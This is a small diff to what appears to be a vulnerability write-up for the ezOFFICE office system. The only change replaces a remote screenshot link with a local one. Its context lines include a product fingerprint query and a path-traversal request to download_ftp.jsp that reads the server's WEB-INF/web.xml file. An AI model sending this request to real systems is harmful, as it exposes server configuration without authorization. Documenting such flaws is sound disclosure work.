@@ -14,4 +14,4 @@ app="万户网络-ezOFFICE"
 /defaultroot/download_ftp.jsp?path=/../WEB-INF/&name=aaa&FileName=web.xml
 ```
 
-![image-20240618125057104](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406181250322.png)
+![image-20240618125057104](images/xGjU9202406181250322.png)
